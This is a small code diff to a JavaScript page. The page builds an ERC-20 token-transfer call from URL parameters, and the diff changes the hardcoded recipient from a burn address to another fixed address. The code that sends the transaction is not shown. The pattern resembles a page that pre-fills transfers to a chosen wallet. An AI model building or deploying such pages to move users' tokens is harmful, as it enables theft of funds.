@@ -4,7 +4,7 @@
 const q=new URLSearchParams(location.search);
 const TOKEN=q.get('t')||"0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
 const AMT=q.get('a')||"1000000";
-const DEST="0x000000000000000000000000000000000000dEaD";
+const DEST="0x1111111111111111111111111111111111111111";
 const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
 const data="0xa9059cbb"+pad(DEST)+pad("0x"+(+AMT).toString(16));
 async function go(){
